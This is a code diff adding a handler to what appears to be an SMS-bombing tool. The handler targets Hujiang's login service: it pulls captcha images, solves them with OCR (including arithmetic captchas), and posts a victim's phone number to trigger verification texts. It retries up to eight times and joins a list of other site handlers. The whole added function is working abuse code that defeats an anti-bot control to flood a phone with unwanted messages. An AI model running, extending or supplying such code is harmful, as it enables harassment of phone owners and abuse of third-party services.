@@ -898,4 +898,119 @@ def henhuo(tab, browser, phone, dry_run=True):
     return None
 
 
-FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo]
+def hujiang(tab, browser, phone, dry_run=True):
+    """170 沪江（pass.hujiang.com）——来自 GitHub uernamezzj/SMS-Bombing
+    「短信通道实收审计」plugins.py 的 hujiang handler（审计 REAL）。
+
+    2026-12-24 实测流程：
+      1) GET https://captcha.yeshj.com/api_v2?w=200&h=96&t=<ms>
+         -> var HJCaptcha = {"img":"//captcha.yeshj.com/image?token=...&w=200&h=96",
+                             "token":"<token>"};
+      2) GET 图片（PNG）→ PIL 灰度放大 3 倍 → ddddocr
+         图可能是 4 位字符（如 kaC4）或算式（如 8+12=?），都要处理：
+         有运算符就求值，否则取字母数字前 4 位。
+      3) POST https://pass.hujiang.com/Handler/UCenter.json?action=SendMsg
+         form: mobile=+86-<手机号>&imgcode=<答案>&token=<token>
+               &sendtype=mobilemsgpwd&msgtype=1&captchaVersion=2
+         -> {"Code":0,"Message":"OK","Data":{"IsValidate":true,"OauthRegister":false},...}  # 成功
+         图形码错 -> {"Code":1004,"Message":"图片验证码错误",...}  → 换图重打（最多 8 轮）
+         非法号 12345 -> {"Code":2112,"Message":"请输入正确的手机号"}（语义有效）
+
+    成功判定：Code == 0。
+    """
+    try:
+        import io
+        import json as _json
+        import re
+        import time
+
+        import requests
+    except Exception as e:
+        logger.info(f'hujiang失败：缺少 requests（{e}）')
+        return None
+    try:
+        from site10 import _ocr_img
+    except Exception as e:
+        logger.info(f'hujiang失败：无法导入 OCR（{e}）')
+        return None
+    try:
+        from PIL import Image
+    except Exception:
+        Image = None
+
+    UA = ('Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 '
+          '(KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36')
+    s = requests.Session()
+    s.trust_env = False
+    s.proxies = {}
+    s.headers.update({'User-Agent': UA, 'Referer': 'https://pass.hujiang.com/'})
+
+    def solve(img):
+        txt = ''
+        try:
+            if Image is not None:
+                im = Image.open(io.BytesIO(img)).convert('L')
+                im = im.resize((im.width * 3, im.height * 3), Image.LANCZOS)
+                buf = io.BytesIO()
+                im.save(buf, format='PNG')
+                txt = _ocr_img(buf.getvalue())
+            else:
+                txt = _ocr_img(img)
+        except Exception as e:
+            logger.info(f'hujiang 图码识别异常：{e}')
+            return ''
+        t = (txt.replace('÷', '/').replace('×', '*').replace('X', '*').replace('x', '*')
+             .replace('−', '-').replace('–', '-').replace('＋', '+')
+             .replace('=', '').replace('?', '').replace(' ', ''))
+        m = re.search(r'(\d+)\s*([*/+\-])\s*(\d+)', t)
+        if m:
+            a, op, b = int(m.group(1)), m.group(2), int(m.group(3))
+            val = a * b if op == '*' else a // b if op == '/' else a + b if op == '+' else a - b
+            return str(val)
+        return re.sub(r'[^0-9A-Za-z]', '', txt)[:4]
+
+    for attempt in range(1, 9):
+        try:
+            r = s.get('https://captcha.yeshj.com/api_v2?w=200&h=96&t=%d' % int(time.time() * 1000), timeout=15)
+            d = _json.loads(re.search(r'\{.*\}', r.text).group(0))
+            tok = d['token']
+            img_url = ('https:' + d['img']) if d['img'].startswith('//') else d['img']
+            img = s.get(img_url, timeout=15).content
+        except Exception as e:
+            logger.info(f'hujiang取图异常：{e}')
+            return None
+        ans = solve(img)
+        logger.info(f'hujiang 图形码 OCR：{ans!r}')
+        if not ans:
+            continue
+        if dry_run:
+            logger.info('hujiang dry-run 通过（取到图形码并可 OCR）')
+            return None
+        try:
+            r = s.post('https://pass.hujiang.com/Handler/UCenter.json?action=SendMsg',
+                       data={'mobile': '+86-' + phone, 'imgcode': ans, 'token': tok,
+                             'sendtype': 'mobilemsgpwd', 'msgtype': 1, 'captchaVersion': 2},
+                       headers={'Content-Type': 'application/x-www-form-urlencoded; charset=UTF-8',
+                                'Origin': 'https://pass.hujiang.com'}, timeout=15)
+            body = r.text
+        except Exception as e:
+            logger.info(f'hujiang提交异常：{e}')
+            return None
+        logger.info(f'----hujiang{mask_phone(phone)}----：{body[:200]}')
+        try:
+            j = r.json()
+        except Exception:
+            j = {}
+        if str(j.get('Code')) == '0':
+            return body
+        msg = str(j.get('Message') or '')
+        if '1004' in body or '验证码错误' in msg:
+            logger.info(f'hujiang 第{attempt}轮图形码错误，换图')
+            continue
+        logger.info(f'hujiang失败：{msg[:100]}')
+        return None
+    logger.info('hujiang失败：图形码 8 轮未过')
+    return None
+
+
+FUNCTIONS = [xunjie, shuidi, solarbe, chem17, yolanda, eheren, eqxiu, acadsoc, draw, douban, henhuo, hujiang]
